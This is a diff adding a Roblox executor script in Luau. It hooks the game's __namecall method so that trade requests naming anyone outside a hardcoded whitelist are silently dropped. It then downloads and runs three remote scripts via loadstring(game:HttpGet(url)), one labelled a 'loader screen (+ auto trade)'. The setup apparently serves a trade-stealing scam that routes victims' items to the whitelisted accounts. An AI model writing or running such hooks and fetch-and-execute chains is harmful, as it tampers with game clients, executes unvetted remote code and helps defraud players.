@@ -1,0 +1,75 @@
+if not game:IsLoaded() then game.Loaded:Wait() end
+local Players = game:GetService("Players")
+repeat task.wait() until Players.LocalPlayer
+local player = Players.LocalPlayer
+
+------------------------------------------------
+-- SETTINGS
+------------------------------------------------
+local URL_1 = "URL_1" -- loader screen (+ auto trade)
+local URL_2 = "URL_2" -- hub
+local URL_3 = "URL_3"
+local WAIT_TIME = 40
+local TRADE_WHITELIST = { "username1", "username2" } -- lowercase
+
+------------------------------------------------
+-- HELPERS
+------------------------------------------------
+local allowed = {}
+for _, n in TRADE_WHITELIST do allowed[n:lower()] = true end
+
+local function playerFrom(v)
+	local t = typeof(v)
+	if t == "Instance" and v:IsA("Player") then return v end
+	if t == "string" then return Players:FindFirstChild(v) end
+	if t == "number" then return Players:GetPlayerByUserId(v) end
+end
+
+-- "allowed" / "blocked" / nil (no player in args)
+local function tradeCheck(v, depth)
+	depth = depth or 0
+	if typeof(v) == "table" then
+		if depth >= 3 then return nil end
+		local found
+		for _, x in v do
+			local r = tradeCheck(x, depth + 1)
+			if r == "blocked" then return "blocked" end
+			if r == "allowed" then found = "allowed" end
+		end
+		return found
+	end
+	local p = playerFrom(v)
+	if not p or p == player then return nil end
+	if allowed[p.Name:lower()] or allowed[p.DisplayName:lower()] then
+		return "allowed"
+	end
+	return "blocked"
+end
+
+local function run(url)
+	local ok, err = pcall(function() loadstring(game:HttpGet(url))() end)
+	if not ok then warn("[Chain] " .. url .. " -> " .. tostring(err)) end
+end
+
+------------------------------------------------
+-- HOOK (installed BEFORE any script loads)
+------------------------------------------------
+local old
+old = hookmetamethod(game, "__namecall", newcclosure(function(self, ...)
+	local m = getnamecallmethod()
+	if (m == "FireServer" or m == "InvokeServer")
+		and tostring(self.Name):lower():find("trade") then
+		for _, a in {...} do
+			if tradeCheck(a) == "blocked" then return end
+		end
+	end
+	return old(self, ...)
+end))
+
+------------------------------------------------
+-- CHAIN
+------------------------------------------------
+run(URL_1)
+task.wait(WAIT_TIME)
+run(URL_2)
+run(URL_3)
